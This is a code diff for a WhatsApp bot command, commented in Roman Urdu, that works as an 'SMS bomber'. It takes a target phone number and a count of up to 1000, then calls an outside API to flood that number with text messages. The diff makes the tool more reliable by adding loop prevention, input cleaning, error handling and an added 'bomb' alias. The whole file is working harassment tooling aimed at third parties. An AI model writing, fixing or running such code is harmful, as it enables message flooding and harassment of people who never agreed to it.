@@ -1,5 +1,5 @@
 // ═══════════════════════════════════════════════════════════════════
-//  AQDAS MD — SMS Bomber Command (.num)
+//  AQDAS MD — SMS Bomber Command (.num) [Anti-Loop Fixed]
 //  API: https://api.ramzan-ahsan.workers.dev/api/sms
 // ═══════════════════════════════════════════════════════════════════
 
@@ -10,9 +10,9 @@ import { fileURLToPath } from 'url';
 const __filename = fileURLToPath(import.meta.url);
 const __dirname = path.dirname(__filename);
 
-// Har user ke step (state) yaad rakhne ke liye
 const states = new Map();
 const hookedSocks = new WeakSet();
+const sentMsgIds = new Set(); // ✅ Loop rokne ke liye
 
 function ensureHook(ctx) {
     const sock = ctx.sock;
@@ -25,52 +25,68 @@ function ensureHook(ctx) {
         for (const msg of messages) {
             try {
                 if (!msg?.message || !msg.key?.remoteJid) continue;
-                if (!msg.key.fromMe) continue; // Sirf aapke messages process honge
+                if (sentMsgIds.has(msg.key.id)) continue; // ✅ Bot ki khud ki msg ignore karega
+                if (!msg.key.fromMe) continue; // Sirf aapke (owner) messages
                 
                 const jid = msg.key.remoteJid;
                 const state = states.get(jid);
                 if (!state) continue;
 
                 const text = msg.message.conversation || msg.message.extendedTextMessage?.text || '';
-                // Agar command hai ya khali hai toh skip karo
-                if (!text || /^[./!#]/.test(text.trim())) continue; 
+                if (!text) continue;
 
-                const reply = (t) => sock.sendMessage(jid, { text: t }).catch(() => {});
+                // Agar nayi command hai toh skip karo (taake state kharab na ho)
+                if (/^[./!#]/.test(text.trim())) continue; 
 
-                // ✅ Step 2: Count Process Karna
+                const reply = async (t) => {
+                    const sent = await sock.sendMessage(jid, { text: t }).catch(() => {});
+                    if (sent?.key?.id) sentMsgIds.add(sent.key.id);
+                    return sent;
+                };
+
+                // ✅ Step 2: Count Process
                 if (state.step === 'await_count') {
-                    const count = parseInt(text.trim());
-                    if (isNaN(count) || count <= 0) {
-                        await reply('⚠️ *Galat Count!* Sirf number likhein (Example: 50)');
+                    // Sirf digits nikaalein (agar koi text bhi likha ho toh)
+                    const cleanText = text.replace(/[^0-9]/g, ''); 
+                    
+                    if (!cleanText) continue; // Agar digits nahi hain toh chup chap ignore karega
+
+                    const count = parseInt(cleanText);
+                    
+                    if (count <= 0 || count > 1000) {
+                        await reply('⚠️ *Galat Count!* Sirf 1 se 1000 ke darmiyan number likhein (Example: 50)');
                         continue;
                     }
                     
-                    states.delete(jid); // State clear karein
+                    states.delete(jid); // State clear karein taake loop na bane
 
-                    // 🚀 Boom Real Started Message
+                    // 🚀 BOOM START MESSAGE
                     const stylishStart = `╭━━━〔 🚀 *BOOM REAL STARTED* 〕━━━╮\n` +
                                          `┃ 🎯 *Target* : ${state.phone}\n` +
                                          `┃ 🔢 *Count*  : ${count}\n` +
-                                         `┃ ⚡ *Status* : Processing...\n` +
+                                         `┃ ⚡ *Status* : Hitting API...\n` +
                                          `╰━━━━━━━━━━━━━━━━━━━━━━━━╯`;
                     await reply(stylishStart);
 
-                    // API Call
+                    // 🌐 Real Time API Call
                     try {
                         const url = `https://api.ramzan-ahsan.workers.dev/api/sms?phone=${encodeURIComponent(state.phone)}&count=${count}`;
                         const res = await fetch(url);
+                        
+                        if (!res.ok) throw new Error(`HTTP Error: ${res.status}`);
+                        
                         const data = await res.json().catch(() => ({}));
 
-                        // ✅ Success Message
+                        // ✅ SUCCESS MESSAGE
                         const stylishSuccess = `╭━━━〔 ✅ *SUCCESS* 〕━━━╮\n` +
                                                `┃ 🎯 *Target* : ${state.phone}\n` +
                                                `┃ 🔢 *Count*  : ${count}\n` +
-                                               `┃ 🟢 *Result* : ${data.message || 'SMS Sent successfully'}\n` +
+                                               `┃ 🟢 *Result* : ${data.message || 'Bombing Completed Successfully!'}\n` +
                                                `╰━━━━━━━━━━━━━━━━━━━╯`;
                         await reply(stylishSuccess);
 
                     } catch (err) {
-                        await reply(`❌ *API Error:* ${err.message}`);
+                        await reply(`❌ *API Error:* ${err.message}\n\n_Api down hai ya number limit cross ho chuki hai._`);
                     }
                 }
             } catch (e) {
@@ -82,23 +98,21 @@ function ensureHook(ctx) {
 
 export default {
     name: 'num',
-    alias: ['numbomb', 'smsbomb'],
+    alias: ['numbomb', 'smsbomb', 'bomb'],
     category: 'tools',
     async run(ctx) {
         ensureHook(ctx);
         
-        // Phone number nikalein
         const text = ctx.text || '';
         const phone = text.trim().split(' ')[0]; 
 
         if (!phone || phone.length < 8) {
-            return ctx.reply('📝 *Usage:* .num <phone_number>\nExample: .num 923001234567');
+            return ctx.reply('📝 *Usage:* .num <phone_number>\n\nExample: .num 923001234567');
         }
 
-        // State set karein ke count ka wait kar raha hai
         states.set(ctx.jid, { phone, step: 'await_count' });
 
         // Step 1: Count Maange
-        return ctx.reply(`🎯 *Target:* ${phone}\n\n🔢 *Max Count likhein* (Example: 50):`);
+        return ctx.reply(`🎯 *Target Set:* ${phone}\n\n🔢 *Max Count likhein* (Example: 50):`);
     }
 };
